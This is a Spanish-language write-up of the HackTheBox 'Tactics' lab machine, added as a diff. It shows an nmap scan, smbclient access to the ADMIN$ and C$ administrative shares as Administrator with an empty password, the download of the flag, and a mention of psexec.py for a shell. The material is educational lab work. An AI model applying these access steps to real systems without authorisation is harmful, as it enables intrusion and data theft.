@@ -1,0 +1,245 @@
+---
+titulo: "Tactics"
+plataforma: HackTheBox
+dificultad: Muy fácil
+so: Windows
+fecha: 2026-12-10
+tecnicas:
+  - Escaneo de puertos
+  - SMB
+  - Acceso sin contraseña
+resumen: "Máquina Windows con SMB abierto en la que el usuario Administrator no tiene contraseña. Con smbclient se entra en el recurso administrativo C$, que da acceso a todo el disco, y la flag está en el escritorio del administrador."
+serie:
+  nombre: Starting Point
+  tier: 1
+borrador: false
+---
+
+Máquina del Tier 1 de Starting Point. Las preguntas guiadas (tasks) de HackTheBox aparecen plegadas en la
+sección donde se responden: intenta contestarlas antes de abrirlas.
+
+<Ruta
+  titulo="Camino seguido en Tactics, de la conexión a la flag"
+  pasos={[
+    { titulo: 'nmap -sC -Pn', detalle: '135, 139 y 445/tcp abiertos: SMB' },
+    { titulo: 'smbclient -L -U Administrator', detalle: 'ADMIN$, C$ e IPC$, sin contraseña' },
+    { titulo: 'ADMIN$', detalle: 'Es la carpeta Windows: aquí no están los usuarios' },
+    { titulo: 'C$', detalle: 'Todo el disco C: como administrador' },
+    { titulo: 'get flag.txt', detalle: 'En el escritorio de Administrator', meta: true },
+  ]}
+/>
+
+> La IP `10.129.2.139` es la que tenía la máquina en mi sesión; a ti te saldrá otra.
+
+## Reconocimiento
+
+Lo primero es comprobar que llega la conexión con la máquina:
+
+<Cmd c="ping 10.129.2.139" notas={{ "10.129.2.139": "IP de la máquina objetivo." }} />
+
+Lo detengo con `Ctrl+C`:
+
+```text
+64 bytes from 10.129.2.139: icmp_seq=1 ttl=127 time=7.37 ms
+64 bytes from 10.129.2.139: icmp_seq=2 ttl=127 time=7.68 ms
+64 bytes from 10.129.2.139: icmp_seq=3 ttl=127 time=7.72 ms
+^C
+--- 10.129.2.139 ping statistics ---
+3 packets transmitted, 3 received, 0% packet loss, time 2003ms
+```
+
+En mi sesión la máquina sí responde al ping. Aun así, la primera task avisa de que el cortafuegos de Windows
+puede bloquear los paquetes ICMP. En ese caso nmap creería que la máquina está apagada y no escanearía nada,
+así que hay que decirle que se salte ese descubrimiento previo.
+
+<Pista titulo="Tarea 1 · ¿Qué opción de nmap sirve para enumerar máquinas cuando el cortafuegos de Windows bloquea nuestros paquetes ICMP de ping?">
+  **-Pn**: trata el host como activo y se salta el descubrimiento por ping.
+</Pista>
+
+## Enumeración
+
+Escaneo con `-Pn` y con los scripts por defecto de nmap (`-sC`):
+
+<Cmd c="nmap -sC -Pn 10.129.2.139" notas={{ "10.129.2.139": "IP de la máquina objetivo." }} />
+
+```text
+Not shown: 997 filtered tcp ports (no-response)
+PORT    STATE SERVICE
+135/tcp open  msrpc
+139/tcp open  netbios-ssn
+445/tcp open  microsoft-ds
+
+Host script results:
+| smb2-security-mode:
+|   3:1:1:
+|_    Message signing enabled but not required
+| smb2-time:
+|   date: 2026-12-10T22:48:52
+|_  start_date: N/A
+```
+
+Casi todos los puertos aparecen como **filtrados** (el cortafuegos no contesta) y solo quedan tres abiertos:
+135 (RPC de Windows), 139 (NetBIOS) y **445**, el de SMB. Los scripts `smb2-*` confirman que en el 445 hay
+un servidor SMB.
+
+<Pista titulo="Tarea 2 · ¿Qué significan las siglas SMB?">
+  **Server Message Block**.
+</Pista>
+
+<Pista titulo="Tarea 3 · ¿En qué puerto escucha SMB por defecto?">
+  En el **445**.
+</Pista>
+
+### Los recursos compartidos
+
+Para ver qué recursos ofrece el servidor uso `smbclient`. En mi Pwnbox tuve que instalarlo primero (y apt
+actualizó de paso los paquetes de Samba). Como no recordaba la opción para listar, probé `smbclient -h`,
+que no existe, pero el mensaje de uso que devuelve la muestra: `-L|--list=HOST`.
+
+<Pista titulo="Tarea 4 · ¿Qué opción de la línea de comandos le damos a smbclient para listar los recursos compartidos disponibles?">
+  **-L**.
+</Pista>
+
+Listo los recursos entrando como `Administrator`, el administrador de Windows:
+
+<Cmd
+  c="smbclient -L 10.129.2.139 -U Administrator"
+  notas={{ "10.129.2.139": "IP de la máquina objetivo.", "Administrator": "Cuenta de administrador de Windows." }}
+/>
+
+Cuando pide la contraseña, la dejo **vacía** (solo Enter), y entra:
+
+```text
+Password for [WORKGROUP\Administrator]:
+
+	Sharename       Type      Comment
+	---------       ----      -------
+	ADMIN$          Disk      Remote Admin
+	C$              Disk      Default share
+	IPC$            IPC       Remote IPC
+Reconnecting with SMB1 for workgroup listing.
+do_connect: Connection to 10.129.2.139 failed (Error NT_STATUS_RESOURCE_NAME_NOT_FOUND)
+Unable to connect with SMB1 -- no workgroup available
+```
+
+Las tres líneas del final solo dicen que no ha podido listar el grupo de trabajo por SMB1; la lista de
+recursos ya está arriba. Son los tres que Windows crea por defecto, y todos acaban en `$`: es la marca de
+los **recursos administrativos**, que están ocultos y pensados para la administración remota.
+
+<Pista titulo="Tarea 5 · ¿Qué carácter al final del nombre de un recurso compartido indica que es administrativo?">
+  **$**.
+</Pista>
+
+## Acceso inicial
+
+### ADMIN$: la carpeta de Windows
+
+Mi primera idea fue entrar en `ADMIN$`:
+
+<Cmd
+  c="smbclient \\\\10.129.2.139\\ADMIN$ -U Administrator"
+  notas={{ "\\\\10.129.2.139\\ADMIN$": "Recurso ADMIN$ de la máquina objetivo (las barras invertidas van dobladas para la shell)." }}
+/>
+
+Con la contraseña vacía me deja pasar, pero al listar con `dir` lo que aparece es el contenido de
+`C:\Windows` (`System32`, `explorer.exe`, `notepad.exe`, `regedit.exe`…). Por eso, al intentar ir al
+escritorio del administrador, la ruta no existe:
+
+```text
+smb: \> cd Users/Administrator/Desktop
+cd \Users\Administrator\Desktop\: NT_STATUS_OBJECT_PATH_NOT_FOUND
+```
+
+### C$: todo el disco
+
+El recurso que da acceso a todo el disco `C:` es `C$`:
+
+<Pista titulo="Tarea 6 · ¿Qué recurso administrativo accesible en la máquina permite ver todo el sistema de ficheros?">
+  **C$**.
+</Pista>
+
+<Cmd
+  c="smbclient \\\\10.129.2.139\\C$ -U Administrator"
+  notas={{ "\\\\10.129.2.139\\C$": "Recurso C$ de la máquina objetivo (las barras invertidas van dobladas para la shell)." }}
+/>
+
+De nuevo con la contraseña vacía, estoy dentro de la raíz del disco:
+
+```text
+smb: \> dir
+  $Recycle.Bin                      DHS        0  Wed Apr 21 11:23:49 2021
+  Config.Msi                        DHS        0  Wed Jul  7 14:04:56 2021
+  Documents and Settings          DHSrn        0  Wed Apr 21 11:17:12 2021
+  pagefile.sys                      AHS 738197504  Thu Dec 10 17:41:51 2026
+  PerfLogs                            D        0  Sat Sep 15 03:19:00 2018
+  Program Files                      DR        0  Wed Jul  7 14:04:24 2021
+  Program Files (x86)                 D        0  Wed Jul  7 14:03:38 2021
+  ProgramData                        DH        0  Tue Sep 13 12:27:53 2022
+  Recovery                         DHSn        0  Wed Apr 21 11:17:15 2021
+  System Volume Information         DHS        0  Wed Apr 21 11:34:04 2021
+  Users                              DR        0  Wed Apr 21 11:23:18 2021
+  Windows                             D        0  Wed Jul  7 14:05:23 2021
+```
+
+Bajo por `Users\Administrator\Desktop`:
+
+```text
+smb: \> cd Users\
+smb: \Users\> cd Administrator\
+smb: \Users\Administrator\> cd Desktop\
+smb: \Users\Administrator\Desktop\> dir
+  .                                  DR        0  Thu Apr 22 03:16:03 2021
+  ..                                 DR        0  Thu Apr 22 03:16:03 2021
+  desktop.ini                       AHS      282  Wed Apr 21 11:23:32 2021
+  flag.txt                            A       32  Fri Apr 23 05:39:00 2021
+```
+
+### La flag
+
+La descargo con `get` y salgo:
+
+```text
+smb: \Users\Administrator\Desktop\> get flag.txt
+getting file \Users\Administrator\Desktop\flag.txt of size 32 as flag.txt (1.0 KiloBytes/sec) (average 1.0 KiloBytes/sec)
+smb: \Users\Administrator\Desktop\> exit
+```
+
+<Pista titulo="Tarea 7 · ¿Qué comando podemos usar para descargar los ficheros que encontremos en el recurso SMB?">
+  **get**.
+</Pista>
+
+Ya en Pwnbox, la leo:
+
+<Cmd c="cat flag.txt" notas={{ "flag.txt": "Fichero descargado del escritorio de Administrator." }} />
+
+La flag no se publica: la tienes que conseguir tú.
+
+<Pista titulo="Flag · Envía la flag que está en el escritorio del administrador">
+  Está en `C:\Users\Administrator\Desktop\flag.txt`. Entra en el recurso `C$` como `Administrator`,
+  descárgala con `get` y léela en tu equipo.
+</Pista>
+
+## Escalada de privilegios
+
+No hace falta: entro desde el principio como `Administrator`, la cuenta con más privilegios de Windows, y
+el recurso `C$` ya me da todo el disco.
+
+La última task pregunta por otra forma de aprovechar las mismas credenciales: la colección Impacket incluye
+una herramienta que, en lugar de solo ficheros, da una shell interactiva en el sistema.
+
+<Pista titulo="Tarea 8 · ¿Qué herramienta de la colección Impacket sirve para obtener una shell interactiva en el sistema?">
+  **psexec.py**.
+</Pista>
+
+## Lecciones aprendidas
+
+- **Qué fallé:** en Pwnbox tuve que instalar `smbclient` antes de empezar. Después probé a conectarme a una
+  IP equivocada (`10.10.10.131`, que no era la de mi máquina) y busqué el escritorio del administrador dentro
+  de `ADMIN$`, sin darme cuenta de que ese recurso es solo la carpeta `C:\Windows`.
+- **Lo que enseña la máquina:** los recursos administrativos (`ADMIN$`, `C$`) existen en todos los Windows,
+  pero solo una cuenta de administrador puede entrar. Si esa cuenta no tiene contraseña, cualquiera con
+  acceso al puerto 445 puede leer todo el disco.
+- **Qué haré la próxima vez:** antes de conectarme, copiar la IP desde la página de la máquina, y recordar
+  que `C$` es la raíz del disco y `ADMIN$` es `C:\Windows`.
+
+{/* Redactado por Claude a partir de tus apuntes; revisa sobre todo las frases de "Lecciones aprendidas". */}
